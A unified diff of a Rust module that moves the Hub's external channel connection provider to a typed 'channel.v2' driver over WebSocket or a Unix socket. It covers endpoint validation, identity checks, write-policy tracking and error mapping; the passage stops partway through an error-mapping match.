@@ -1,115 +1,127 @@
-//! [`ExtWs`]: the Hub's side of one kind of connection to an external channel service. One object
-//! is every view of the channel side: how a connection is made and verified
-//! ([`ConnectionProvider`]), acting as you ([`ActAsUser`]), the media of its messages
-//! ([`MediaFetch`]), history for an agent ([`HistoryRead`]) and people ([`ProfileAdapter`]). The
-//! feed itself is [`super::ExtWsHook`].
+//! [`ExtWs`]: the Hub's side of a `channel.v2` connection (local Hub-supervised plugin over Unix
+//! Domain Socket or remote self-hosted gateway over WebSocket). One object implements every view:
+//! [`ConnectionProvider`], [`ActAsUser`], [`ChannelAdapter`], [`MediaFetch`], [`HistoryRead`],
+//! [`ProfileAdapter`], and [`crate::connector::ConnectorTools`].
 //!
-//! Every call goes over the connection's live session when its feed runs, or else over a session
-//! opened for that call and closed after it.
+//! Every call reuses the connection's live [`WireChannelDriver`] when [`super::ExtWsHook`] is
+//! running, or opens a short-lived `channel.v2` session for that call and closes it on drop.
 
-use std::collections::{HashMap, HashSet};
-use std::sync::atomic::{AtomicU32, Ordering};
+use std::collections::HashMap;
 use std::sync::{Arc, Mutex};
 use std::time::Duration;
-use steve_runtime::policy::{Backoff, Jitter, Retry};
 
 use async_trait::async_trait;
 use serde_json::{Value, json};
+use steve_channel_api::{
+    AccountMode, AssetId, AuthState, CHANNEL_PROFILE_ID, ChannelDriver, ChannelError,
+    ChannelErrorCode, ChannelHello, ContentBlock, DeleteMessageReq, DisconnectReq, DisconnectRes,
+    ErrorDetail, HistoryOrder, HistoryReq, IdempotencyKey, IdentityKeyKind, InlineNode,
+    MediaDownloadReq, MemberListReq, MentionTarget, MessageLocator, MessageSourceId,
+    PlatformMessageId, PrincipalId, PrincipalRef, ProfileCallReq, ProfileLookupReq, RawJson,
+    ReactionId, ReactionOp, ReactionReq, ReactionValue, RemoteSpaceId, RevokeStatus,
+    SemanticReaction, SpaceKind as V2SpaceKind, ThreadId, ThreadTarget, TimestampMs, UpstreamState,
+    WritePolicy,
+};
+use steve_channel_wire::{
+    CFG_PLUGIN_ID, CFG_REVOKE_HINT, ChannelTransport, EndpointRefusal, FIELD_PIN, FIELD_SOCK,
+    FIELD_TOKEN, FIELD_URL, WireChannelDriver, WireTiming, WsEndpoint, is_valid_bearer_token,
+};
 use steve_flow::AdapterError;
 use steve_modules::accounts::connections::{
     AccountInfo, AuthKind, BlockScope, CapSpec, CapState, ConnCx, ConnectionProvider, FieldDef,
-    FieldOut, Health, Integration, Owner, ProviderError, StartCx, area_of, cap_state,
+    FieldOut, Health, Integration, Owner, ProviderError, StartCx, UpstreamCredentialInfo,
+    UpstreamRevoke, area_of, cap_state,
 };
-use tokio::time::Instant;
-use zeroize::Zeroizing;
 
-use super::endpoint::{self, Endpoint};
-use super::session::{CallError, OpenError, Session, Timing};
-use super::wire::Identity;
-use super::wire::{
-    self, Handle, HandleKind, Reason, SessionStatus, WireMessage, WireSender, WritePolicy,
-};
+use super::wire::{self, Identity};
 use super::{ADAPTER, BOT_ADAPTER, SYSTEM};
 use crate::channel::{
-    ActAsUser, ActTarget, ChannelAdapter, ChannelFeatures, HandleRef, InboundMessage, MemberInfo,
-    Mention, MessageRef, OutContent, Profile, ProfileAdapter, ProfileAnswer, ProfileQuery,
-    ReactionKind, SendKey, Sender, Sent, SpaceInfo, SpaceKind,
+    ActAsUser, ActTarget, ChannelAdapter, ChannelFeatures, InboundMessage, MemberInfo, MessageRef,
+    OutContent, Profile, ProfileAdapter, ProfileAnswer, ProfileQuery, ReactionKind, SendKey, Sent,
+    SpaceInfo,
 };
+use crate::drivers::BoundDriver;
 use crate::history::HistoryRead;
+use crate::inbound_v2;
 use crate::media::{MediaError, MediaFetch};
+use crate::outbound_v2::{self, OutboundAttribution, OutboundBody, OutboundIntent};
 
-/// The credential form's keys: the URL and the pin go to `config`, the token to the vault.
-pub const URL: &str = "url";
-pub const TOKEN: &str = "token";
-pub const PIN: &str = "pin";
-/// `config` keys `verify` stores: the realm and your primary handle as the service gave them.
+/// Credential form & Vault field keys.
+pub const SOCK: &str = FIELD_SOCK;
+pub const URL: &str = FIELD_URL;
+pub const TOKEN: &str = FIELD_TOKEN;
+pub const PIN: &str = FIELD_PIN;
+
+/// `connections.config` keys populated by `verify` / reconnect.
 pub const REALM: &str = "realm";
 pub const ME: &str = "me";
-/// `connections.config` key: the platform the service said it reaches (hello `platform`, §16), a
-/// provider id. Kept current on every connect; the 接入 page lists the connection under it.
 pub const PLATFORM: &str = steve_modules::accounts::connections::PLATFORM_KEY;
-/// `connections.config` key written by the Hub when connecting an installed plugin: the bounded
-/// manifest plugin id used for metrics (never trusted from remote `hello` fields).
-pub const PLUGIN_ID: &str = "plugin_id";
-/// `connections.config` key recording whether the service's hello declared the full messaging
-/// feature set (`wire::REQUIRED_FEATURES`), distinguishing messaging bridges from connector-only
-/// plugins (such as `calendar.v1` sources).
+pub const PLUGIN_ID: &str = CFG_PLUGIN_ID;
 pub const CHANNEL_MESSAGING: &str = "channel_messaging";
-/// Optional copyable manual revocation command/hint declared by the plugin manifest.
-pub const REVOKE_HINT: &str = "revoke_hint";
-/// Recorded from `hello.features` on verify: whether the service exposes the `disconnect` RPC.
+pub const REVOKE_HINT: &str = CFG_REVOKE_HINT;
 pub const SUPPORTS_REVOKE: &str = "supports_revoke";
-/// Optional RPC feature name allowing a plugin to revoke upstream credentials on disconnect.
-const FEATURE_DISCONNECT: &str = "disconnect";
+
+/// Non-IM profile id for multi-domain workspace connector operations (`ops.manifest` / `ops.call`).
+const WORKSPACE_OPS_PROFILE: &str = "workspace_ops.v1";
+
+/// Last service-reported policy, for display only. Authorization always checks the live session.
+const WRITE_POLICY: &str = "write_policy";
+const WRITE_POLICY_AT: &str = "write_policy_checked_at";
+
 /// Upper bound on trying to revoke upstream credentials during local disconnect.
 const REVOKE_TIMEOUT: Duration = Duration::from_secs(5);
 /// Maximum UTF-8 byte length accepted for a manual revocation hint.
 const MAX_MANUAL_HINT_BYTES: usize = 256;
-/// Last service-reported policy, for display only. Authorization always uses the live session.
-const WRITE_POLICY: &str = "write_policy";
-const WRITE_POLICY_AT: &str = "write_policy_checked_at";
-
-/// How many times a read or a write is tried again (§2, §7).
-const RETRIES: usize = 3;
-/// Messages per history page and pages per gap and per chat (§5.5).
-pub const GAP_PAGE: usize = 50;
-pub const GAP_PAGES: usize = 10;
+/// Longest history window requested per `list_history` range (31 days).
+const MAX_HISTORY_RANGE_MS: i64 = 31 * 24 * 3_600_000;
+/// Maximum history pages fetched per explicit [`HistoryRead::read`] request.
+const HISTORY_MAX_PAGES: usize = 10;
+/// Default page limit requested per `list_history` call.
+const HISTORY_PAGE_LIMIT: u32 = 50;
+/// Maximum member pages fetched per [`ChannelAdapter::members`] request.
+const MEMBER_MAX_PAGES: usize = 20;
+/// Default page limit requested per `list_members` call.
+const MEMBER_PAGE_LIMIT: u32 = 200;
+/// Maximum profile IDs requested per `lookup_profiles` batch.
+const PROFILE_BATCH_LIMIT: usize = 100;
 
 fn lock<T>(m: &Mutex<T>) -> std::sync::MutexGuard<'_, T> {
     m.lock().unwrap_or_else(|e| e.into_inner())
 }
 
-/// A token bucket pacing one connection's writes (§2).
-struct Bucket {
-    tokens: f64,
-    at: Instant,
+/// Active live `channel.v2` wire session shared between [`ExtWsHook`] and [`ExtWs`] views.
+pub(crate) struct LiveV2Session {
+    pub(crate) driver: Arc<WireChannelDriver>,
+    pub(crate) connector: Mutex<Option<crate::connector::Manifest>>,
 }
 
-impl Bucket {
-    fn take(&mut self, now: Instant, rate: f64, burst: f64) -> Option<Duration> {
-        self.tokens = (self.tokens + now.duration_since(self.at).as_secs_f64() * rate).min(burst);
-        self.at = now;
-        if self.tokens >= 1.0 {
-            self.tokens -= 1.0;
-            None
-        } else {
-            Some(Duration::from_secs_f64((1.0 - self.tokens) / rate))
+impl LiveV2Session {
+    pub(crate) fn new(
+        driver: Arc<WireChannelDriver>,
+        connector: Option<crate::connector::Manifest>,
+    ) -> Self {
+        Self {
+            driver,
+            connector: Mutex::new(connector),
         }
+    }
+
+    pub(crate) fn connector(&self) -> Option<crate::connector::Manifest> {
+        lock(&self.connector).clone()
     }
 }
 
-/// The live sessions of the feeds, by connection id, and each connection's write pacing.
+/// Registry of active live `channel.v2` sessions by `connection_id`.
 #[derive(Default)]
 pub(crate) struct Registry {
-    live: Mutex<HashMap<String, Arc<Session>>>,
-    buckets: Mutex<HashMap<String, Bucket>>,
+    live: Mutex<HashMap<String, Arc<LiveV2Session>>>,
 }
 
-/// The external channel connection (`ext_ws`).
+/// The external `channel.v2` channel provider (`ext_ws` / `ext_ws.bot`).
 pub struct ExtWs {
     identity: Identity,
     fields: Vec<FieldDef>,
-    pub(crate) timing: Timing,
+    pub(crate) timing: WireTiming,
     pub(crate) reg: Registry,
 }
 
@@ -119,32 +131,66 @@ impl Default for ExtWs {
     }
 }
 
-/// Who `me.get` says is signed in (§4.1).
-#[derive(Debug, Clone, PartialEq)]
-pub struct Me {
-    pub identity: Identity,
-    pub realm: String,
-    pub primary: Handle,
-    /// The name `me.get` gave, else the primary handle's value.
-    pub display: String,
-    /// `me.get` gave a name (`display` is not the handle's value).
-    pub named: bool,
-    pub aliases: Vec<Handle>,
+/// Why opening a `channel.v2` wire session failed (for [`super::ExtWsHook`] backoff decisions).
+#[derive(Debug)]
+pub(crate) enum OpenFail {
+    Auth(ProviderError),
+    Fatal(ProviderError),
+    Transient(ProviderError),
+}
+
+impl OpenFail {
+    pub(crate) fn into_provider(self) -> ProviderError {
+        match self {
+            Self::Auth(e) | Self::Fatal(e) | Self::Transient(e) => e,
+        }
+    }
+}
+
+/// A borrowed `channel.v2` driver for one RPC; an ephemeral one is closed on drop.
+struct Use {
+    driver: Arc<WireChannelDriver>,
+    connector: Option<crate::connector::Manifest>,
+    own: bool,
+}
+
+impl Drop for Use {
+    fn drop(&mut self) {
+        if self.own {
+            self.driver.close();
+        }
+    }
 }
 
 impl ExtWs {
     pub fn new() -> Self {
-        Self::with_timing(Timing::default())
+        Self::with_timing(WireTiming::default())
     }
 
     pub fn bot() -> Self {
-        Self::bot_with_timing(Timing::default())
+        Self::bot_with_timing(WireTiming::default())
     }
 
-    pub fn bot_with_timing(timing: Timing) -> Self {
+    pub fn bot_with_timing(timing: WireTiming) -> Self {
         Self {
             identity: Identity::Bot,
             ..Self::with_timing(timing)
+        }
+    }
+
+    pub fn with_timing(timing: WireTiming) -> Self {
+        Self {
+            identity: Identity::Self_,
+            fields: vec![
+                FieldDef::plain(URL, "渠道服务地址")
+                    .with_hint("wss://…；明文 ws:// 只允许 127.0.0.1 或 ::1"),
+                FieldDef::secret(TOKEN, "访问令牌"),
+                FieldDef::plain(PIN, "证书指纹")
+                    .optional()
+                    .with_hint("自签名证书时填 sha256:<64 位十六进制>"),
+            ],
+            timing,
+            reg: Registry::default(),
         }
     }
 
@@ -165,25 +211,12 @@ impl ExtWs {
         }
     }
 
-    /// With other waits (tests).
-    pub fn with_timing(timing: Timing) -> Self {
-        Self {
-            identity: Identity::Self_,
-            fields: vec![
-                FieldDef::plain(URL, "渠道服务地址")
-                    .with_hint("wss://…；明文 ws:// 只允许 127.0.0.1 或 ::1"),
-                FieldDef::secret(TOKEN, "访问令牌"),
-                FieldDef::plain(PIN, "证书指纹")
-                    .optional()
-                    .with_hint("自签名证书时填 sha256:<64 位十六进制>"),
-            ],
-            timing,
-            reg: Registry::default(),
-        }
+    fn require_account_mode(&self, mode: AccountMode) -> Result<(), ProviderError> {
+        self.require_identity(Identity::from_account_mode(mode))
     }
 
-    /// The feed's session of connection `conn` is this one from now on (`None`: it ended).
-    pub(crate) fn set_live(&self, conn: &str, s: Option<Arc<Session>>) {
+    /// Registers or clears the feed's live `channel.v2` session for `conn`.
+    pub(crate) fn set_live(&self, conn: &str, s: Option<Arc<LiveV2Session>>) {
         let mut live = lock(&self.reg.live);
         match s {
             Some(s) => {
@@ -195,179 +228,94 @@ impl ExtWs {
         }
     }
 
-    fn live(&self, conn: &str) -> Option<Arc<Session>> {
+    fn live(&self, conn: &str) -> Option<Arc<LiveV2Session>> {
         lock(&self.reg.live)
             .get(conn)
-            .filter(|s| !s.is_closed())
+            .filter(|s| !s.driver.is_closed())
             .cloned()
     }
 
-    /// The endpoint and token of connection `cx`, checked again before every dial (§1).
-    pub(crate) async fn endpoint(
+    /// Resolves and validates the [`ChannelTransport`] for connection `cx`.
+    ///
+    /// - Remote WebSocket gateway: `config.url` (validated with host guard + optional `config.pin`)
+    ///   plus Vault secret `token`.
+    /// - Local Hub-supervised plugin: no `config.url`; Vault secret `socket_path` (which can only
+    ///   be stored by in-process `steve-hub::plugins::connect`, never via HTTP `POST /api/connections`).
+    pub(crate) async fn transport_of(
         &self,
         cx: &ConnCx,
-    ) -> Result<(Endpoint, Zeroizing<String>), ProviderError> {
-        let url = cx.config_str(URL).unwrap_or_default();
-        let ep = endpoint::check(url, cx.config_str(PIN))
-            .map_err(|e| ProviderError::Rejected(e.message()))?;
-        let token = cx.secret(TOKEN).await?;
-        if !endpoint::token_ok(&token) {
-            return Err(ProviderError::Rejected(endpoint::Refused::Token.message()));
+    ) -> Result<ChannelTransport, ProviderError> {
+        if let Some(url) = cx.config_str(URL).map(str::trim).filter(|u| !u.is_empty()) {
+            let endpoint = WsEndpoint::parse(url, cx.config_str(PIN))
+                .map_err(|r| ProviderError::Rejected(refusal_message(r)))?;
+            endpoint
+                .check_host_guard()
+                .map_err(|r| ProviderError::Rejected(refusal_message(r)))?;
+            let token = cx.secret(TOKEN).await?;
+            if !is_valid_bearer_token(&token) {
+                return Err(ProviderError::Rejected(refusal_message(
+                    EndpointRefusal::Token,
+                )));
+            }
+            Ok(ChannelTransport::WebSocket { endpoint, token })
+        } else {
+            #[cfg(unix)]
+            {
+                let sock = cx.secret(SOCK).await?;
+                ChannelTransport::unix(sock.as_str()).map_err(map_channel_err)
+            }
+            #[cfg(not(unix))]
+            {
+                Err(ProviderError::Unsupported)
+            }
         }
-        Ok((ep, token))
     }
 
-    /// Opens a session of connection `cx` and asks who is signed in.
-    pub(crate) async fn open(
-        &self,
-        cx: &ConnCx,
-    ) -> Result<
-        (
-            Arc<Session>,
-            tokio::sync::mpsc::Receiver<super::session::Note>,
-            Me,
-        ),
-        OpenFail,
-    > {
-        let (ep, token) = self.endpoint(cx).await.map_err(OpenFail::Provider)?;
-        let now = cx.connections().modules().clock.now();
-        let plugin = cx
+    /// Opens a fresh `channel.v2` wire session for `cx` and verifies that `AccountMode` matches
+    /// this provider's declared identity (`Self_` vs `Bot`).
+    pub(crate) async fn open(&self, cx: &ConnCx) -> Result<Arc<WireChannelDriver>, OpenFail> {
+        let transport = self.transport_of(cx).await.map_err(classify_provider_err)?;
+        let plugin_label = cx
             .config_str(PLUGIN_ID)
             .filter(|id| wire::valid_plugin_id(id))
-            .unwrap_or_else(|| self.adapter());
-        let (s, notes) = Session::open(&ep, &token, self.timing, now, plugin)
+            .unwrap_or_else(|| self.adapter())
+            .to_owned();
+        let driver = WireChannelDriver::connect(&transport, plugin_label, self.timing)
             .await
-            .map_err(OpenFail::Open)?;
-        drop(token);
-        match me(&s).await {
-            Ok(m) => {
-                if let Err(e) = self.require_identity(m.identity) {
-                    s.close(1000, "identity changed");
-                    return Err(OpenFail::Provider(e));
-                }
-                Ok((s, notes, m))
-            }
-            Err(e) => {
-                s.close(1000, "me.get failed");
-                Err(OpenFail::Provider(call_err(e)))
-            }
+            .map_err(classify_open_channel_err)?;
+        let hello = driver.handshake();
+        if let Err(e) = self.require_account_mode(hello.account_mode) {
+            driver.close();
+            return Err(OpenFail::Auth(e));
         }
+        Ok(Arc::new(driver))
     }
 
-    /// A session to call on: the feed's, or one opened for this call (closed when the returned
-    /// guard goes) whose identity is checked first.
+    /// Returns the feed's live driver, or dials an ephemeral one after checking identity stability.
     async fn session(&self, cx: &ConnCx) -> Result<Use, ProviderError> {
-        if let Some(s) = self.live(cx.id()) {
-            return Ok(Use { s, own: false });
+        if let Some(live) = self.live(cx.id()) {
+            return Ok(Use {
+                driver: live.driver.clone(),
+                connector: live.connector(),
+                own: false,
+            });
         }
-        let (s, _notes, me) = self.open(cx).await.map_err(OpenFail::into_provider)?;
-        if let Err(e) = same_identity(cx.config(), &me) {
-            s.close(1000, "account changed");
+        let driver = self.open(cx).await.map_err(OpenFail::into_provider)?;
+        let hello = driver.handshake().clone();
+        if let Err(e) = same_identity(cx.config(), &hello) {
+            driver.close();
             return Err(e);
         }
-        Self::remember_write_policy(cx, &s).await;
-        Ok(Use { s, own: true })
+        Self::remember_write_policy(cx, hello.write_policy).await;
+        Ok(Use {
+            driver,
+            connector: None,
+            own: true,
+        })
     }
 
-    /// Waits for the connection's next write slot (§2: `write_per_sec`, `write_burst`).
-    async fn pace(&self, conn: &str, s: &Session) {
-        let Some(rate) = s.limits().write_per_sec else {
-            return;
-        };
-        let burst = f64::from(s.limits().write_burst.unwrap_or(1).max(1));
-        loop {
-            let wait = {
-                let mut b = lock(&self.reg.buckets);
-                let now = Instant::now();
-                let e = b.entry(conn.to_string()).or_insert(Bucket {
-                    tokens: burst,
-                    at: now,
-                });
-                e.take(now, rate, burst)
-            };
-            let Some(wait) = wait else { return };
-            tokio::time::sleep(wait).await;
-        }
-    }
-
-    /// One write as you: paced, retried with the same idempotency key on `rate_limited` (after
-    /// its hint plus up to 20 %) and on transient errors (§2, §4.4).
-    async fn write(
-        &self,
-        cx: &ConnCx,
-        method: &'static str,
-        feature: &str,
-        mut params: Value,
-        key: Option<String>,
-    ) -> Result<Value, ProviderError> {
-        self.hub_writable(cx)?;
-        let u = self.session(cx).await?;
-        let s = &u.s;
-        writable(s)?;
-        let mut method = method;
-        if !s.has(feature) {
-            // a service that cannot reply in place still posts in the chat
-            if method == "messages.reply" && s.has("messages.send") {
-                method = "messages.send";
-                if let Some(o) = params.as_object_mut() {
-                    o.remove("to");
-                    o.remove("in_thread");
-                }
-            } else {
-                return Err(ProviderError::Unsupported);
-            }
-        }
-        params["expected_sender"] = expected_sender(cx)?;
-        params["expected_identity"] = self.identity.name().into();
-        if let Some(k) = key {
-            params["idempotency_key"] = k.into();
-        }
-        let policy = rpc_backoff(Duration::from_secs(1), Duration::from_secs(60));
-        let calls = AtomicU32::new(0);
-        let keyed = params.get("idempotency_key").is_some();
-        policy
-            .retry(
-                || {
-                    calls.fetch_add(1, Ordering::Relaxed);
-                    let params = params.clone();
-                    let (policy, calls) = (&policy, &calls);
-                    async move {
-                        self.pace(cx.id(), s).await;
-                        // Recheck live authorization after every pace/backoff, including retries.
-                        self.hub_writable(cx).map_err(|e| (e, Retry::Stop))?;
-                        writable(s).map_err(|e| (e, Retry::Stop))?;
-                        match s.call(method, params, s.timing().call).await {
-                            Ok(v) => Ok(v),
-                            Err(e) => {
-                                let retry = rpc_retry(
-                                    &policy,
-                                    calls.load(Ordering::Relaxed) - 1,
-                                    &e,
-                                    Some(keyed),
-                                );
-                                if e.reason() == Some(Reason::WriteForbidden) {
-                                    s.forbid_writes();
-                                    Self::remember_write_policy(cx, s).await;
-                                }
-                                if let Some(Reason::AccountChanged | Reason::Unauthorized) =
-                                    e.reason()
-                                {
-                                    s.close(1000, "account changed");
-                                }
-                                Err((write_err(e), retry))
-                            }
-                        }
-                    }
-                },
-                |(_, retry)| *retry,
-            )
-            .await
-            .map_err(|(e, _)| e)
-    }
-
-    /// All personal writes, including recall/reactions and direct connector dispatch, share the
-    /// account's existing Hub switch. Re-read the row, including paused/revoked status, each time.
-    /// A local denial must not be remembered as a provider-side write block.
+    /// All personal writes (sending, reactions, recall, and write connector ops) share the
+    /// account's Hub `msg.send_as_user` capability switch. Re-reads live row every time.
     fn hub_writable(&self, cx: &ConnCx) -> Result<(), ProviderError> {
         if self.identity == Identity::Self_ {
             cx.connections()
@@ -377,216 +325,161 @@ impl ExtWs {
         Ok(())
     }
 
-    pub(crate) async fn remember_write_policy(cx: &ConnCx, s: &Session) {
-        let policy = Value::from(s.status().write_policy.name());
+    pub(crate) async fn remember_write_policy(cx: &ConnCx, policy: WritePolicy) {
+        let val = Value::from(write_policy_name(policy));
         let at = cx.connections().modules().clock.now();
         cx.connections()
             .update_config(cx.ws(), cx.id(), move |c| {
-                if c.get(WRITE_POLICY) == Some(&policy) {
+                if c.get(WRITE_POLICY) == Some(&val) {
                     return false;
                 }
-                c[WRITE_POLICY] = policy;
+                c[WRITE_POLICY] = val;
                 c[WRITE_POLICY_AT] = at.into();
                 true
             })
             .await;
     }
 
-    /// One read, retried up to 3 times on transient errors (§2).
-    pub(crate) async fn read(
-        s: &Session,
-        method: &'static str,
-        params: Value,
-        timeout: Duration,
-    ) -> Result<Value, CallError> {
-        let policy = rpc_backoff(Duration::from_millis(500), Duration::from_secs(30));
-        let calls = AtomicU32::new(0);
-        policy
-            .retry(
-                || {
-                    calls.fetch_add(1, Ordering::Relaxed);
-                    let params = params.clone();
-                    async move {
-                        let result = s.call(method, params, timeout).await;
-                        if result
-                            .as_ref()
-                            .is_err_and(|e| e.reason() == Some(Reason::Unsupported))
-                        {
-                            s.drop_feature(method);
-                        }
-                        result
-                    }
-                },
-                |e| {
-                    if s.is_closed() {
-                        Retry::Stop
-                    } else {
-                        rpc_retry(&policy, calls.load(Ordering::Relaxed) - 1, e, None)
-                    }
-                },
-            )
-            .await
-    }
-}
-
-/// Why opening a session for a connection failed.
-#[derive(Debug)]
-pub(crate) enum OpenFail {
-    Provider(ProviderError),
-    Open(OpenError),
-}
-
-impl OpenFail {
-    pub(crate) fn into_provider(self) -> ProviderError {
-        match self {
-            Self::Provider(p) => p,
-            Self::Open(o) => open_err(o),
+    /// Runtime write capability code gating non-read-only connector operations.
+    fn write_gate_cap(&self) -> &'static str {
+        match self.identity {
+            Identity::Self_ => "msg.send_as_user",
+            Identity::Bot => "msg.send",
         }
     }
 }
 
-/// An [`OpenError`] for the connection's health and the user.
-pub(crate) fn open_err(e: OpenError) -> ProviderError {
-    match e {
-        OpenError::Auth(_) => ProviderError::Auth(steve_i18n::t!("channels.ext_ws.unauthorized")),
-        OpenError::Refused(m) => ProviderError::Rejected(m),
-        OpenError::Version(m) => {
-            ProviderError::Rejected(steve_i18n::t!("channels.ext_ws.version", detail = m))
-        }
-        OpenError::Missing(m) => ProviderError::Rejected(steve_i18n::t!(
-            "channels.ext_ws.missing_features",
-            features = m.join(", ")
-        )),
-        OpenError::Transport(m) => {
-            ProviderError::Transient(steve_i18n::t!("channels.ext_ws.unreachable", detail = m))
-        }
+pub(crate) const fn write_policy_name(p: WritePolicy) -> &'static str {
+    match p {
+        WritePolicy::Allowed => "allowed",
+        WritePolicy::Restricted => "restricted",
+        WritePolicy::Forbidden => "forbidden",
     }
 }
 
-/// A [`CallError`] for the caller (§7's "What the Hub does").
-pub(crate) fn call_err(e: CallError) -> ProviderError {
-    match e {
-        CallError::Rpc(r) => match r.reason {
-            Reason::Unauthorized => {
-                ProviderError::Auth(steve_i18n::t!("channels.ext_ws.unauthorized"))
-            }
-            Reason::AccountChanged => {
-                ProviderError::Auth(steve_i18n::t!("channels.ext_ws.account_changed"))
-            }
-            Reason::Unsupported => ProviderError::Unsupported,
-            Reason::SessionExpired => {
-                ProviderError::Rejected(steve_i18n::t!("channels.ext_ws.session_expired"))
-            }
-            Reason::SessionLocked => {
-                ProviderError::Rejected(steve_i18n::t!("channels.ext_ws.session_locked"))
-            }
-            Reason::WriteForbidden => ProviderError::Blocked(
-                BlockScope::Connection,
-                format!(
-                    "{} [ext_ws write_forbidden (-32006)]",
-                    steve_i18n::t!("channels.ext_ws.read_only")
-                ),
-            ),
-            Reason::TargetForbidden => ProviderError::Blocked(
-                BlockScope::Target,
-                format!(
-                    "{} [ext_ws target_forbidden (-32016)]",
-                    steve_i18n::t!("channels.ext_ws.target_forbidden")
-                ),
-            ),
-            Reason::Invalid
-            | Reason::NotFound
-            | Reason::Forbidden
-            | Reason::TooLarge
-            | Reason::IdempotencyConflict => ProviderError::Rejected(steve_i18n::t!(
-                "channels.ext_ws.refused",
-                detail = r.to_string()
-            )),
-            _ => ProviderError::Transient(steve_i18n::t!(
-                "channels.ext_ws.unavailable",
-                detail = r.to_string()
-            )),
-        },
-        CallError::TooLarge => ProviderError::Rejected(steve_i18n::t!("channels.ext_ws.too_large")),
-        e => ProviderError::Transient(steve_i18n::t!(
-            "channels.ext_ws.unavailable",
-            detail = e.to_string()
-        )),
-    }
-}
-
-/// A [`CallError`] of a write: as [`call_err`], except that `forbidden` on a write is the
-/// credential's missing write permission, which every later write meets too (§7).
-pub(crate) fn write_err(e: CallError) -> ProviderError {
-    match &e {
-        CallError::Rpc(r) if r.reason == Reason::Forbidden => ProviderError::Blocked(
-            BlockScope::Connection,
-            steve_i18n::t!("channels.ext_ws.refused", detail = r.to_string()),
+fn refusal_message(r: EndpointRefusal) -> String {
+    match r {
+        EndpointRefusal::Scheme => steve_i18n::t!("channels.ext_ws.url_scheme"),
+        EndpointRefusal::Shape => {
+            steve_i18n::t!("channels.ext_ws.url_shape", why = "invalid URL")
+        }
+        EndpointRefusal::Query => steve_i18n::t!("channels.ext_ws.url_query"),
+        EndpointRefusal::PlainNotLoopback => steve_i18n::t!("channels.ext_ws.url_plain"),
+        EndpointRefusal::Pin => steve_i18n::t!("channels.ext_ws.pin"),
+        EndpointRefusal::Token => steve_i18n::t!("channels.ext_ws.token_shape"),
+        EndpointRefusal::HostForbidden => steve_i18n::t!(
+            "channels.ext_ws.refused",
+            detail = "host forbidden by STEVE_FORBID_REAL_HOSTS"
         ),
-        _ => call_err(e),
     }
 }
 
-/// A session borrowed for one call; one opened for it is closed after.
-struct Use {
-    s: Arc<Session>,
-    own: bool,
+fn classify_provider_err(e: ProviderError) -> OpenFail {
+    match e {
+        e @ ProviderError::Auth(_) => OpenFail::Auth(e),
+        e @ ProviderError::Transient(_) => OpenFail::Transient(e),
+        e => OpenFail::Fatal(e),
+    }
 }
 
-impl Drop for Use {
-    fn drop(&mut self) {
-        if self.own {
-            self.s.close(1000, "done");
+fn classify_open_channel_err(err: ChannelError) -> OpenFail {
+    match err.code {
+        ChannelErrorCode::AuthRevoked
+        | ChannelErrorCode::AuthExpired
+        | ChannelErrorCode::AccountChanged => OpenFail::Auth(map_channel_err(err)),
+        ChannelErrorCode::UnsupportedVersion
+        | ChannelErrorCode::InvalidRequest
+        | ChannelErrorCode::CapabilityUnsupported => OpenFail::Fatal(map_channel_err(err)),
+        _ => OpenFail::Transient(map_channel_err(err)),
+    }
+}
+
+/// Translates a typed `channel.v2` [`ChannelError`] into a Hub [`ProviderError`].
+pub(crate) fn map_channel_err(err: ChannelError) -> ProviderError {
+    match err.code {
+        ChannelErrorCode::AuthRevoked | ChannelErrorCode::AuthExpired => {
+            ProviderError::Auth(steve_i18n::t!("channels.ext_ws.unauthorized"))
         }
-    }
-}
-
-fn rpc_backoff(base: Duration, max: Duration) -> Backoff {
-    Backoff {
-        base,
-        max,
-        factor: 2,
-        jitter: Jitter::None,
-        attempts: Some(RETRIES as u32),
-        reset_after: None,
-    }
-}
-
-// `write`: None for reads, Some(keyed) for writes. Keep timeout safety and the protocol's
-// inclusive millisecond jitter while Backoff owns attempts, exponential caps and sleeping.
-fn rpc_retry(policy: &Backoff, attempt: u32, error: &CallError, write: Option<bool>) -> Retry {
-    match (error, error.reason()) {
-        (CallError::Rpc(r), Some(Reason::RateLimited)) => {
-            let delay = if let Some(ms) = r.retry_after_ms() {
-                Duration::from_millis(ms)
-                    + Jitter::Full.milliseconds(Duration::from_millis(ms / 5), &mut rand::rng())
-            } else {
-                Jitter::Full.milliseconds(policy.delay(attempt, &mut rand::rng()), &mut rand::rng())
+        ChannelErrorCode::AccountChanged => {
+            ProviderError::Auth(steve_i18n::t!("channels.ext_ws.account_changed"))
+        }
+        ChannelErrorCode::SessionLocked => {
+            ProviderError::Rejected(steve_i18n::t!("channels.ext_ws.session_locked"))
+        }
+        ChannelErrorCode::UnsupportedVersion => {
+            let detail = match &err.detail {
+                ErrorDetail::UnsupportedVersion { supported } => supported
+                    .iter()
+                    .map(u32::to_string)
+                    .collect::<Vec<_>>()
+                    .join(", "),
+                _ => err.to_string(),
             };
-            Retry::After(delay)
+            ProviderError::Rejected(steve_i18n::t!("channels.ext_ws.version", detail = detail))
         }
-        (_, Some(Reason::Internal | Reason::UpstreamUnavailable | Reason::Timeout)) => {
-            Retry::After(
-                Jitter::Full
-                    .milliseconds(policy.delay(attempt, &mut rand::rng()), &mut rand::rng()),
-            )
-        }
-        (CallError::Timeout, None) => match write {
-            None => Retry::Now,
-            Some(true) => Retry::After(
-                Jitter::Full
-                    .milliseconds(policy.delay(attempt, &mut rand::rng()), &mut rand::rng()),
+        ChannelErrorCode::CapabilityUnsupported => ProviderError::Unsupported,
+        ChannelErrorCode::WriteForbidden => ProviderError::Blocked(
+            BlockScope::Connection,
+            format!(
+                "{} [ext_ws write_forbidden (-32006)]",
+                steve_i18n::t!("channels.ext_ws.read_only")
             ),
-            Some(false) => Retry::Stop,
-        },
-        _ => Retry::Stop,
+        ),
+        ChannelErrorCode::TargetForbidden => ProviderError::Blocked(
+            BlockScope::Target,
+            format!(
+                "{} [ext_ws target_forbidden (-32016)]",
+                steve_i18n::t!("channels.ext_ws.target_forbidden")
+            ),
+        ),
+        ChannelErrorCode::ContentTooLarge => {
+            ProviderError::Rejected(steve_i18n::t!("channels.ext_ws.too_large"))
+        }
+        ChannelErrorCode::InvalidRequest
+        | ChannelErrorCode::MessageNotFound
+        | ChannelErrorCode::MessageNotEditable
+        | ChannelErrorCode::SpaceNotFound
+        | ChannelErrorCode::ThreadNotFound
+        | ChannelErrorCode::NotSpaceMember
+        | ChannelErrorCode::SpaceArchived
